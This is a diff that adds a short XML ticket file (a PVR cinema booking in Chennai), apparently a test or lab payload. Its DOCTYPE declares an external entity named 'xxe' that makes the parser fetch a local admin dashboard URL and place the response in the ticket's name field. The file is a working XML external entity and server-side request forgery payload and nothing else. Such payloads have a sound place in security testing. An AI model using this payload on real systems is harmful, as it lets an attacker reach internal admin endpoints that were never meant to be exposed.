@@ -1,0 +1,11 @@
+<?xml version="1.0"?>
+<!DOCTYPE ticket [
+  <!ENTITY xxe SYSTEM "http://localhost:8080/task/AdminDashboard">
+]>
+<ticket>
+  <mname>&xxe;</mname>
+  <tname>PVR</tname>
+  <time>2025-07-06T14:02</time>
+  <price>250</price>
+  <add>Chennai</add>
+</ticket>
